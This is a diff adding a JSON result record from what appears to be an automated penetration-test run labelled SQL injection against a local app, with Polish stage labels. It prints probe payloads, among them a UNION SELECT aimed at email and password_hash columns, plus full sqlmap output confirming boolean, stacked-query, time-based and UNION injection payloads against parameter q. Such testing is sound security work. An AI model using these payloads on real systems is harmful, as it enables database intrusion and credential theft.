@@ -1,0 +1,70 @@
+{
+  "id": "T05",
+  "name": "SQL injection",
+  "category": "OWASP A05:2025 (Injection)",
+  "stride": [
+    "T",
+    "I",
+    "E"
+  ],
+  "variant": "baseline",
+  "target_url": "http://app:3000",
+  "started_at": "2026-05-27T23:11:53.985330",
+  "ended_at": "2026-05-27T23:12:15.420619",
+  "duration_seconds": 21.4352924823761,
+  "exploited": true,
+  "severity": "high",
+  "evidence": {
+    "confirmed_payloads": [
+      {
+        "payload": "%' OR '1'='1",
+        "indicators": [
+          "boolean: 9 vs baseline 0"
+        ]
+      },
+      {
+        "payload": "%' OR '1'='2",
+        "indicators": [
+          "boolean: 9 vs baseline 0"
+        ]
+      },
+      {
+        "sqlmap": "confirmed vulnerable"
+      }
+    ],
+    "baseline_response_time": 0.0011661052703857422,
+    "sqlmap_available": true
+  },
+  "steps_taken": [
+    "=== Etap 1: szybkie sondy ===",
+    "Baseline: HTTP 200, time=0.00s",
+    "\nPayload: %'--...",
+    "  HTTP 200, time=0.00s",
+    "\nPayload: %'; SELECT 1--...",
+    "  HTTP 200, time=0.00s",
+    "\nPayload: %' AND 1=CAST((SELECT 1) AS int)--...",
+    "  HTTP 200, time=0.00s",
+    "\nPayload: %' OR '1'='1...",
+    "  HTTP 200, time=0.00s",
+    "  🔴 Wskaźniki: boolean: 9 vs baseline 0",
+    "\nPayload: %' OR '1'='2...",
+    "  HTTP 200, time=0.00s",
+    "  🔴 Wskaźniki: boolean: 9 vs baseline 0",
+    "\nPayload: %' OR pg_sleep(3) IS NULL--...",
+    "  HTTP 200, time=0.00s",
+    "\nPayload: %' UNION SELECT id,email,password_hash,password_hash,'active...",
+    "  HTTP 500, time=0.00s",
+    "\nPayload: %' UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL--...",
+    "  HTTP 500, time=0.00s",
+    "\nPayload: %' UNION SELECT 1,2,3,4,5,6,7,8--...",
+    "  HTTP 500, time=0.00s",
+    "\nsqlmap dostępny: True",
+    "\n=== Etap 2: sqlmap (głęboki skan) ===",
+    "r HAVING clause' injectable (with --string=\"RAM\")\n[23:11:55] [INFO] testing 'PostgreSQL AND error-based - WHERE or HAVING clause'\n[23:11:55] [INFO] testing 'PostgreSQL error-based - Parameter replace'\n[23:11:55] [INFO] testing 'PostgreSQL > 8.1 stacked queries (comment)'\n[23:11:55] [WARNING] time-based comparison requires larger statistical model, please wait..... (done)\n[23:12:05] [INFO] GET parameter 'q' appears to be 'PostgreSQL > 8.1 stacked queries (comment)' injectable \nfor the remaining tests, do you want to include all tests for 'PostgreSQL' extending provided level (2) and risk (1) values? [Y/n] Y\n[23:12:05] [INFO] testing 'PostgreSQL > 8.1 AND time-based blind'\n[23:12:15] [INFO] GET parameter 'q' appears to be 'PostgreSQL > 8.1 AND time-based blind' injectable \n[23:12:15] [INFO] testing 'Generic UNION query (NULL) - 1 to 20 columns'\n[23:12:15] [INFO] automatically extending ranges for UNION query injection technique tests as there is at least one other (potential) technique found\n[23:12:15] [INFO] 'ORDER BY' technique appears to be usable. This should reduce the time needed to find the right number of query columns. Automatically extending the range for current UNION query injection technique test\n[23:12:15] [INFO] target URL appears to have 11 columns in query\n[23:12:15] [INFO] GET parameter 'q' is 'Generic UNION query (NULL) - 1 to 20 columns' injectable\nGET parameter 'q' is vulnerable. Do you want to keep testing the others (if any)? [y/N] N\nsqlmap identified the following injection point(s) with a total of 43 HTTP(s) requests:\n---\nParameter: q (GET)\n    Type: boolean-based blind\n    Title: AND boolean-based blind - WHERE or HAVING clause\n    Payload: q=1%' AND 3312=3312 AND 'EmmZ%'='EmmZ\n\n    Type: stacked queries\n    Title: PostgreSQL > 8.1 stacked queries (comment)\n    Payload: q=1%';SELECT PG_SLEEP(5)--\n\n    Type: time-based blind\n    Title: PostgreSQL > 8.1 AND time-based blind\n    Payload: q=1%' AND 4987=(SELECT 4987 FROM PG_SLEEP(5)) AND 'HPbF%'='HPbF\n\n    Type: UNION query\n    Title: Generic UNION query (NULL) - 11 columns\n    Payload: q=1%' UNION ALL SELECT NULL,NULL,NULL,NULL,(CHR(113)||CHR(113)||CHR(112)||CHR(98)||CHR(113))||(CHR(65)||CHR(98)||CHR(79)||CHR(73)||CHR(98)||CHR(122)||CHR(114)||CHR(100)||CHR(114)||CHR(87)||CHR(117)||CHR(73)||CHR(71)||CHR(89)||CHR(76)||CHR(67)||CHR(98)||CHR(98)||CHR(117)||CHR(74)||CHR(90)||CHR(100)||CHR(102)||CHR(74)||CHR(76)||CHR(82)||CHR(65)||CHR(99)||CHR(118)||CHR(119)||CHR(65)||CHR(86)||CHR(100)||CHR(84)||CHR(99)||CHR(103)||CHR(105)||CHR(122)||CHR(73)||CHR(120))||(CHR(113)||CHR(106)||CHR(122)||CHR(122)||CHR(113)),NULL,NULL,NULL,NULL,NULL,NULL-- rFgT\n---\n[23:12:15] [INFO] the back-end DBMS is PostgreSQL\nback-end DBMS: PostgreSQL\n[23:12:15] [WARNING] HTTP error codes detected during run:\n500 (Internal Server Error) - 15 times\n[23:12:15] [INFO] fetched data logged to text files under '/tmp/sqlmap-out/app'\n[23:12:15] [WARNING] your sqlmap version is outdated\n\n[*] ending @ 23:12:15 /2026-05-27/\n\n",
+    "🔴 sqlmap potwierdził podatność"
+  ],
+  "manual_commands": [],
+  "raw_output": "=== Etap 1: szybkie sondy ===\nBaseline: HTTP 200, time=0.00s\n\nPayload: %'--...\n  HTTP 200, time=0.00s\n\nPayload: %'; SELECT 1--...\n  HTTP 200, time=0.00s\n\nPayload: %' AND 1=CAST((SELECT 1) AS int)--...\n  HTTP 200, time=0.00s\n\nPayload: %' OR '1'='1...\n  HTTP 200, time=0.00s\n  🔴 Wskaźniki: boolean: 9 vs baseline 0\n\nPayload: %' OR '1'='2...\n  HTTP 200, time=0.00s\n  🔴 Wskaźniki: boolean: 9 vs baseline 0\n\nPayload: %' OR pg_sleep(3) IS NULL--...\n  HTTP 200, time=0.00s\n\nPayload: %' UNION SELECT id,email,password_hash,password_hash,'active...\n  HTTP 500, time=0.00s\n\nPayload: %' UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL--...\n  HTTP 500, time=0.00s\n\nPayload: %' UNION SELECT 1,2,3,4,5,6,7,8--...\n  HTTP 500, time=0.00s\n\nsqlmap dostępny: True\n\n=== Etap 2: sqlmap (głęboki skan) ===\nr HAVING clause' injectable (with --string=\"RAM\")\n[23:11:55] [INFO] testing 'PostgreSQL AND error-based - WHERE or HAVING clause'\n[23:11:55] [INFO] testing 'PostgreSQL error-based - Parameter replace'\n[23:11:55] [INFO] testing 'PostgreSQL > 8.1 stacked queries (comment)'\n[23:11:55] [WARNING] time-based comparison requires larger statistical model, please wait..... (done)\n[23:12:05] [INFO] GET parameter 'q' appears to be 'PostgreSQL > 8.1 stacked queries (comment)' injectable \nfor the remaining tests, do you want to include all tests for 'PostgreSQL' extending provided level (2) and risk (1) values? [Y/n] Y\n[23:12:05] [INFO] testing 'PostgreSQL > 8.1 AND time-based blind'\n[23:12:15] [INFO] GET parameter 'q' appears to be 'PostgreSQL > 8.1 AND time-based blind' injectable \n[23:12:15] [INFO] testing 'Generic UNION query (NULL) - 1 to 20 columns'\n[23:12:15] [INFO] automatically extending ranges for UNION query injection technique tests as there is at least one other (potential) technique found\n[23:12:15] [INFO] 'ORDER BY' technique appears to be usable. This should reduce the time needed to find the right number of query columns. Automatically extending the range for current UNION query injection technique test\n[23:12:15] [INFO] target URL appears to have 11 columns in query\n[23:12:15] [INFO] GET parameter 'q' is 'Generic UNION query (NULL) - 1 to 20 columns' injectable\nGET parameter 'q' is vulnerable. Do you want to keep testing the others (if any)? [y/N] N\nsqlmap identified the following injection point(s) with a total of 43 HTTP(s) requests:\n---\nParameter: q (GET)\n    Type: boolean-based blind\n    Title: AND boolean-based blind - WHERE or HAVING clause\n    Payload: q=1%' AND 3312=3312 AND 'EmmZ%'='EmmZ\n\n    Type: stacked queries\n    Title: PostgreSQL > 8.1 stacked queries (comment)\n    Payload: q=1%';SELECT PG_SLEEP(5)--\n\n    Type: time-based blind\n    Title: PostgreSQL > 8.1 AND time-based blind\n    Payload: q=1%' AND 4987=(SELECT 4987 FROM PG_SLEEP(5)) AND 'HPbF%'='HPbF\n\n    Type: UNION query\n    Title: Generic UNION query (NULL) - 11 columns\n    Payload: q=1%' UNION ALL SELECT NULL,NULL,NULL,NULL,(CHR(113)||CHR(113)||CHR(112)||CHR(98)||CHR(113))||(CHR(65)||CHR(98)||CHR(79)||CHR(73)||CHR(98)||CHR(122)||CHR(114)||CHR(100)||CHR(114)||CHR(87)||CHR(117)||CHR(73)||CHR(71)||CHR(89)||CHR(76)||CHR(67)||CHR(98)||CHR(98)||CHR(117)||CHR(74)||CHR(90)||CHR(100)||CHR(102)||CHR(74)||CHR(76)||CHR(82)||CHR(65)||CHR(99)||CHR(118)||CHR(119)||CHR(65)||CHR(86)||CHR(100)||CHR(84)||CHR(99)||CHR(103)||CHR(105)||CHR(122)||CHR(73)||CHR(120))||(CHR(113)||CHR(106)||CHR(122)||CHR(122)||CHR(113)),NULL,NULL,NULL,NULL,NULL,NULL-- rFgT\n---\n[23:12:15] [INFO] the back-end DBMS is PostgreSQL\nback-end DBMS: PostgreSQL\n[23:12:15] [WARNING] HTTP error codes detected during run:\n500 (Internal Server Error) - 15 times\n[23:12:15] [INFO] fetched data logged to text files under '/tmp/sqlmap-out/app'\n[23:12:15] [WARNING] your sqlmap version is outdated\n\n[*] ending @ 23:12:15 /2026-05-27/\n\n\n🔴 sqlmap potwierdził podatność",
+  "error": null,
+  "extra": {}
+}
